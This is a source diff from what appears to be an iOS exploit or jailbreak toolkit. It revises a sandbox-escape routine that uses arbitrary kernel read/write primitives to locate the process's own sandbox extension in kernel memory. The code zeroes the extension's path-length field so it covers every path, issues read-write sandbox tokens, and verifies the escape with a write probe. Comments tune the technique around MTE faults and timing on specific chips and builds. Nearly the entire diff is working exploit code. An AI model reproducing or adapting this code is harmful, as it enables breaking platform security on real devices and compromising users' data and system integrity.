@@ -221,30 +221,73 @@ static BOOL FindExtension(SandboxWalk *walk, uint64_t set, const char *path,
     return Fail(walk, @"own container extension not found in the set");
 }
 
-// Write one aligned kernel qword and confirm the store landed. The store can
-// finish after the primitive returns (seen on iPhone12,1/24B156), so a stale
-// readback is retried after a pause and the write is issued once more.
-static BOOL WriteWord(SandboxWalk *walk, uint64_t address, uint64_t value,
-                      const char *what) {
+// Clear the extension's path length with the zero carrier only.
+//
+// The unsigned-max carrier must not be used on this record: on H18/A19 it
+// also reads target+0x40 as a side read, which for a small heap record such
+// as the sandbox extension (or its path buffer) lands in a neighbouring
+// allocation with a different MTE tag and faults. The zero carrier touches
+// exactly the eight target bytes. The original length is therefore never
+// written back; releasing the handle afterwards lets the kernel unlink and
+// free the whole record.
+static BOOL ClearLength(SandboxWalk *walk, uint64_t extension,
+                        uint64_t *originalLength) {
+    const uint64_t address = extension + kExtensionLengthOffset;
     if (!IsKernelPointer(address)) {
-        return Fail(walk, @"%s: 0x%llx is not a kernel address", what, address);
+        return Fail(walk, @"extension length: 0x%llx is not a kernel address",
+                    address);
     }
-    if (krw_kwritebuf(address, &value, sizeof value) != KRWStatusOK) {
-        return Fail(walk, @"%s write failed: %@", what, krw_last_error());
+    uint64_t original = 0;
+    if (!Read(walk, address, &original, sizeof original, "extension length")) {
+        return NO;
     }
-    uint64_t check = ~value;
+    if (originalLength) *originalLength = original;
+    if (original == 0) {
+        Log(walk, @"extension length already 0 at 0x%llx", address);
+        return YES;
+    }
+    Log(walk, @"clearing extension length %llu at 0x%llx (zero carrier only)",
+        original, address);
+    int zeroStatus = krw_kzero64(address);
+    if (zeroStatus != KRWStatusOK) {
+        return Fail(walk, @"length clear failed: %@", krw_last_error());
+    }
+    Log(walk, @"zero carrier returned for extension length at 0x%llx; "
+        @"reading back", address);
+    // The zero program can finish its store after the load returns (seen on
+    // iPhone12,1/24B156), so a non-zero readback is retried after a pause,
+    // and on MTE devices the clear is issued once more with krw_kzero64 only.
+    uint64_t check = ~0ULL;
     for (int attempt = 0; attempt < 4; ++attempt) {
-        if (!Read(walk, address, &check, sizeof check, "write readback")) {
+        if (!Read(walk, address, &check, sizeof check, "length readback")) {
             return NO;
         }
-        if (check == value) return YES;
+        if (check == 0) {
+            Log(walk, @"extension length readback 0 at 0x%llx (attempt %d)",
+                address, attempt + 1);
+            return YES;
+        }
+        Log(walk, @"extension length readback 0x%llx at 0x%llx (attempt %d)",
+            check, address, attempt + 1);
         usleep(900 * 1000);
         if (attempt != 1) continue;
-        if (krw_kwritebuf(address, &value, sizeof value) != KRWStatusOK) {
-            return Fail(walk, @"%s retry failed: %@", what, krw_last_error());
+        // The native A13 zero carrier completes as a valid program, and its
+        // completion can publish a small parser value into the word it just
+        // cleared (iPhone12,1/24B156: 0x4447). The engine's buffer write has
+        // an exact-zero route for that case. It is only safe here without
+        // memory tagging, for the reason given above.
+        int tagging = 0;
+        size_t size = sizeof tagging;
+        sysctlbyname("hw.optional.arm.FEAT_MTE", &tagging, &size, NULL, 0);
+        const uint64_t zero = 0;
+        Log(walk, @"reissuing zero-only length clear (tagging=%d)", tagging);
+        int status = tagging ? krw_kzero64(address) :
+            krw_kwritebuf(address, &zero, sizeof zero);
+        if (status != KRWStatusOK) {
+            return Fail(walk, @"length clear failed: %@", krw_last_error());
         }
     }
-    return Fail(walk, @"%s readback 0x%llx != 0x%llx", what, check, value);
+    return Fail(walk, @"length readback 0x%llx after clear", check);
 }
 
 NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
@@ -262,6 +305,7 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
         if (failure) *failure = walk->failure;
         return nil;
     }
+    Log(walk, @"sandbox extension bypass starting (zero-length extension path)");
 
     // 1. An ordinary extension for a directory this process already owns.
     char resolved[PATH_MAX];
@@ -292,6 +336,9 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
         krw_kread_bulk_session_begin() == KRWStatusOK) {
         openedSession = YES;
     }
+    Log(walk, @"bulk kernel read session %@ (window %zu)",
+        openedSession ? @"opened" : @"unavailable",
+        (size_t)info.bulkReadWindowSize);
 
     uint64_t proc = 0, ro = 0, backref = 0, cred = 0, label = 0, sandbox = 0;
     uint64_t set = 0, extension = 0;
@@ -318,95 +365,102 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
         located = FindExtension(walk, set, ownPath, &extension);
     }
 
-    // 3. Patch this real extension in place: its data buffer becomes "/" and
-    //    its length becomes 1, so the read-write extension covers every path.
-    //    Only the extension's own data and length fields are written. No
-    //    cred, ucred, label, list pointer or class pointer is touched, which
-    //    keeps A19 MTE tags and read-only kernel zones intact. The handle is
-    //    kept for the rest of the process, so the extension stays active.
+    // 3. Widen this real extension in place with a zero-only write: its path
+    //    length becomes 0, which makes it a prefix of every path, so the
+    //    read-write extension covers every path. Only the extension's own
+    //    length field is cleared, using the zero carrier. The unsigned-max
+    //    carrier is never used on this small heap record (on H18/A19 its
+    //    target+0x40 side read crosses into a neighbouring MTE-tagged
+    //    allocation and faults). No cred, ucred, label, list pointer, class
+    //    pointer or path pointer is touched, which keeps A19 MTE tags and
+    //    read-only kernel zones intact.
     if (located) {
-        uint64_t data = 0, oldLength = 0, oldPrefix = 0;
+        uint64_t data = 0, oldLength = 0;
         located = ReadPointer(walk, extension + kExtensionPathOffset, &data,
                               "extension data") &&
             Read(walk, extension + kExtensionLengthOffset, &oldLength,
                  sizeof oldLength, "extension length");
-        if (located && (oldLength < sizeof(uint64_t) ||
-                        !IsKernelPointer(data))) {
-            located = Fail(walk, @"own extension data/length invalid "
-                @"(data 0x%llx length %llu)", data, oldLength);
-        }
         if (located) {
-            located = Read(walk, data, &oldPrefix, sizeof oldPrefix,
-                           "extension path prefix");
+            Log(walk, @"extension 0x%llx data 0x%llx length %llu", extension,
+                data, oldLength);
         }
-        if (located && WriteWord(walk, data, 0x2fULL, "extension path") &&
-            WriteWord(walk, extension + kExtensionLengthOffset, 1,
-                      "extension length")) {
-            NSString *probe = [NSString stringWithFormat:
-                @"/private/var/mobile/.vesper_sbx_escape_%d_%u",
-                getpid(), arc4random()];
-            errno = 0;
-            int fd = open(probe.fileSystemRepresentation,
-                          O_WRONLY | O_CREAT | O_EXCL, 0600);
-            int code = errno;
-            if (fd >= 0) {
-                close(fd);
-                unlink(probe.fileSystemRepresentation);
-                patched = YES;
-                Log(walk, @"own extension patched in place: path '/', "
-                    @"length 1 (handle %lld kept active)", handle);
-            } else {
-                Fail(walk, @"sandbox write probe failed after extension "
-                    @"patch (errno %d %s)", code, strerror(code));
-                BOOL restoredPath = WriteWord(walk, data, oldPrefix,
-                                              "extension path restore");
-                BOOL restoredLength = WriteWord(walk,
-                    extension + kExtensionLengthOffset, oldLength,
-                    "extension length restore");
-                Log(walk, @"extension restore path=%d length=%d",
-                    restoredPath, restoredLength);
+        if (located && ClearLength(walk, extension, &oldLength)) {
+            // Issue tokens while the widened extension is active. The tokens
+            // are the access mechanism once the widened record is released,
+            // and the bridge caches them for later launches in this boot.
+            Log(walk, @"issuing %lu sandbox token(s) from widened extension",
+                (unsigned long)paths.count);
+            for (NSString *path in paths) {
+                errno = 0;
+                char *token = sandbox_extension_issue_file(
+                    kReadWriteClass, path.fileSystemRepresentation, 0);
+                if (token) {
+                    tokens[path] = @(token);
+                    free(token);
+                    Log(walk, @"token issued for %@", path);
+                } else {
+                    Log(walk, @"token for %@ refused (errno %d)", path, errno);
+                }
             }
-        } else if (located) {
-            // Restore defensively if only one of the two fields was written.
-            if (WriteWord(walk, data, oldPrefix, "extension path restore")) {
-                (void)WriteWord(walk, extension + kExtensionLengthOffset,
-                                oldLength, "extension length restore");
+            if (tokens.count > 0) {
+                patched = YES;
+            } else {
+                // No token could be issued: fall back to keeping the widened
+                // own extension active, and prove it with a live write probe.
+                Log(walk, @"no sandbox token issued; probing widened own "
+                    @"extension instead");
+                NSString *probe = [NSString stringWithFormat:
+                    @"/private/var/mobile/.vesper_sbx_escape_%d_%u",
+                    getpid(), arc4random()];
+                errno = 0;
+                int fd = open(probe.fileSystemRepresentation,
+                              O_WRONLY | O_CREAT | O_EXCL, 0600);
+                int code = errno;
+                if (fd >= 0) {
+                    close(fd);
+                    unlink(probe.fileSystemRepresentation);
+                    patched = YES;
+                    Log(walk, @"own extension widened in place: length 0, "
+                        @"write probe ok (handle %lld kept active)", handle);
+                } else {
+                    Fail(walk, @"sandbox write probe failed after extension "
+                        @"length clear (errno %d %s)", code, strerror(code));
+                }
             }
         }
     }
 
-    // 4. Keep the handle alive when the patch worked; it is now the process's
-    //    read-write "/" extension. On failure release it so no half-patched
-    //    record stays in the extension set. A token for "/" is optional: it
-    //    lets a later process restore access without the exploit.
-    if (!patched) {
-        if (openedSession) krw_kread_bulk_session_end();
+    // 4. When tokens were issued, release the widened own extension so no
+    //    patched record outlives this call; the tokens drive access and are
+    //    cached per boot. When no token was issued but the probe succeeded,
+    //    keep the handle active for this process. On failure release the handle
+    //    so a cleared record does not outlive this call either.
+    BOOL keepHandle = patched && tokens.count == 0;
+    if (openedSession) {
+        Log(walk, @"ending bulk kernel read session");
+        krw_kread_bulk_session_end();
+        openedSession = NO;
+        Log(walk, @"bulk kernel read session ended");
+    }
+    if (!keepHandle) {
+        Log(walk, @"releasing own extension handle %lld (patched=%d tokens=%lu)",
+            handle, patched, (unsigned long)tokens.count);
         int released = sandbox_extension_release(handle);
-        Log(walk, @"own extension released=%d patched=0", released);
-        Log(walk, @"0 token(s), %u kernel reads, %llu ms",
-            walk->reads, ElapsedMilliseconds(start));
+        Log(walk, @"own extension released=%d patched=%d",
+            released == 0, patched);
+    } else {
+        Log(walk, @"own extension handle %lld kept active (no tokens issued)",
+            handle);
+    }
+
+    Log(walk, @"%lu token(s), %u kernel reads, %llu ms",
+        (unsigned long)tokens.count, walk->reads,
+        ElapsedMilliseconds(start));
+    if (!patched) {
         if (!walk->failure) Fail(walk, @"sandbox extension patch failed");
         if (failure) *failure = walk->failure;
         return nil;
     }
-
-    for (NSString *path in paths) {
-        errno = 0;
-        char *token = sandbox_extension_issue_file(
-            kReadWriteClass, path.fileSystemRepresentation, 0);
-        if (token) {
-            tokens[path] = @(token);
-            free(token);
-            Log(walk, @"token issued for %@", path);
-        } else {
-            Log(walk, @"token for %@ refused (errno %d)", path, errno);
-        }
-    }
-
-    if (openedSession) krw_kread_bulk_session_end();
-    Log(walk, @"%lu token(s), %u kernel reads, %llu ms",
-        (unsigned long)tokens.count, walk->reads,
-        ElapsedMilliseconds(start));
     if (failure) *failure = nil;
     return [tokens copy];
 }
@@ -555,8 +609,8 @@ static BOOL OwnOne(SandboxWalk *walk, uint64_t proc, NSString *path,
         }
         // The group is kept so group-based access by other processes still
         // works. Group 0 moves with the owner: the qword then always exceeds
-        // any small residue a zero carrier can leave (see WriteWord), which
-        // the unsigned-max half of the write would otherwise keep.
+        // any small residue a zero carrier can leave, which the unsigned-max
+        // half of the composed write would otherwise keep.
         const uint32_t newGroup = group != (gid_t)-1 ? group :
             (gid ? gid : owner);
         const uint64_t value = (uint64_t)owner | ((uint64_t)newGroup << 32);
